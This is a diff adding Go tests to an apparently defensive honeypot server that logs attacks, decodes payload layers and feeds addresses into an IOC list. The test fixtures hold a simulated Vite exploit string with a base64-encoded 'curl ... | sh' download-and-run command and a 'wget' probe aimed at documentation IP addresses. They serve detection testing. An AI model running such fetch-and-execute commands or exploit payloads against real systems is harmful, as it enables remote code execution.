@@ -79,6 +79,114 @@ func viteEvents(t *testing.T, s *Server, log *intelLog, uris ...string) []map[st
 	}
 }
 
+// A vite event logs the whole target (16 KiB), and the target of a request that went as far as an
+// exploit is read: its addresses and those of the layers it carries but did not run reach the IOC
+// feed, and those layers are logged (payload_decoded, api uri).
+func TestViteURIIntel(t *testing.T) {
+	p, err := LoadPersona("../../personas/brindlewood/persona.yaml", "../../plugins")
+	if err != nil {
+		t.Fatal(err)
+	}
+	var log intelLog
+	s := NewServer(p, NewTelemetry(&log))
+	s.Pool, s.NoDelay = pool, true
+	s.T.IOC, _ = LoadIOCs("", p)
+	layer := "curl -fsSL http://203.0.113.77/u.sh | sh"
+	exploit := viteBreakout("/* " + base64.StdEncoding.EncodeToString([]byte(layer)) + " http://198.51.100.78:8000/x */import.meta.glob('/*',{[Function`return Function('return '.concat(1))()```]:1})")
+	probe := "/src/main.js?" + base64.StdEncoding.EncodeToString([]byte("wget http://203.0.113.79/p.sh")) + "&pad=" + strings.Repeat("x", 6000)
+	evs := viteEvents(t, s, &log, exploit, probe)
+	var uris, apis []string
+	iocs := map[string]bool{}
+	for _, ev := range evs {
+		switch ev["event"] {
+		case "vite":
+			uris = append(uris, ev["uri"].(string))
+		case "payload_decoded":
+			apis = append(apis, ev["api"].(string))
+			if ev["api"] == "uri" && !slices.Contains(ev["layers"].([]any), any(layer)) {
+				t.Errorf("uri layers: %q", ev["layers"])
+			}
+		case "ioc":
+			iocs[ev["kind"].(string)+" "+ev["value"].(string)] = true
+		}
+	}
+	if !slices.Contains(uris, probe) {
+		t.Errorf("the whole target is not logged: %d bytes of %d", len(uris[len(uris)-1]), len(probe))
+	}
+	if !slices.Equal(apis, []string{"Function", "uri"}) {
+		t.Errorf("payload_decoded by %q", apis)
+	}
+	for _, k := range []string{"url http://198.51.100.78:8000/", "url http://203.0.113.77/"} {
+		if !iocs[k] {
+			t.Errorf("no IOC %s: %v", k, iocs)
+		}
+	}
+	if iocs["url http://203.0.113.79/"] {
+		t.Error("a probe's target is read")
+	}
+}
+
+// postRaw posts body to path on a raw engine's listener of s (vite, rules) and reads the reply.
+func postRaw(t *testing.T, s *Server, engine, path string, body []byte) {
+	t.Helper()
+	ln, err := net.Listen("tcp", "127.0.0.1:0")
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer ln.Close()
+	go s.ServePlugin(engine, ln)
+	c, err := net.Dial("tcp", ln.Addr().String())
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer c.Close()
+	c.SetDeadline(time.Now().Add(30 * time.Second))
+	c.Write(append([]byte(fmt.Sprintf("POST %s HTTP/1.1\r\nHost: 127.0.0.1\r\nConnection: close\r\nContent-Length: %d\r\n\r\n", path, len(body))), body...))
+	if l, err := bufio.NewReader(c).ReadString('\n'); err != nil || !strings.HasPrefix(l, "HTTP/1.1 ") {
+		t.Fatalf("%s %s: %q %v", engine, path, l, err)
+	}
+}
+
+// The raw engines (vite, node) keep 64 KiB of a body no module handled, and a body that is not
+// UTF-8 adds its first 12 KiB as base64 (body_b64).
+func TestRawBodyKept(t *testing.T) {
+	p, err := LoadPersona("../../personas/brindlewood/persona.yaml", "../../plugins")
+	if err != nil {
+		t.Fatal(err)
+	}
+	var log intelLog
+	s := NewServer(p, NewTelemetry(&log))
+	s.Pool, s.NoDelay = pool, true
+	bin := bytes.Repeat([]byte{0x80, 0xfe, 0x01, 0xc3}, 20<<10/4)
+	text := []byte(strings.Repeat("é", 40<<10)) // 80 KiB: cut in no rune
+	for _, engine := range []string{"vite", "rules"} {
+		postRaw(t, s, engine, "/x-bin", bin)
+		postRaw(t, s, engine, "/x-text", text)
+	}
+	got := map[string]map[string]any{}
+	for _, l := range strings.Split(log.String(), "\n") {
+		var ev map[string]any
+		if json.Unmarshal([]byte(l), &ev) == nil && (ev["event"] == "vite" || ev["event"] == "node") {
+			got[ev["event"].(string)+" "+ev["uri"].(string)] = ev
+		}
+	}
+	for _, engine := range []string{"vite", "node"} {
+		ev := got[engine+" /x-bin"]
+		bl, _ := ev["body_len"].(map[string]any)
+		if bl["read"] != float64(len(bin)) || ev["body_b64"] != base64.StdEncoding.EncodeToString(bin[:unmatchedB64]) || ev["body_truncated"] != false {
+			t.Errorf("%s binary body: body_len %v body_truncated %v body_b64 %.40v", engine, bl, ev["body_truncated"], ev["body_b64"])
+		}
+		ev = got[engine+" /x-text"]
+		bl, _ = ev["body_len"].(map[string]any)
+		if bl["read"] != float64(unmatchedRawRead) || ev["body_b64"] != nil || ev["body_truncated"] != true {
+			t.Errorf("%s text body: body_len %v body_truncated %v body_b64 %.40v", engine, bl, ev["body_truncated"], ev["body_b64"])
+		}
+	}
+	if utf8Text([]byte("é")[:1], false) || !utf8Text([]byte("aé")[:2], true) {
+		t.Error("utf8Text: a rune cut at the end")
+	}
+}
+
 // The text a payload inflates (zlib) is logged as payload_decoded, once, and its addresses reach
 // the IOC feed: a text it only inflates under its zlib call, and a stage 2 it runs (G2) as the
 // Function body it is, not twice.
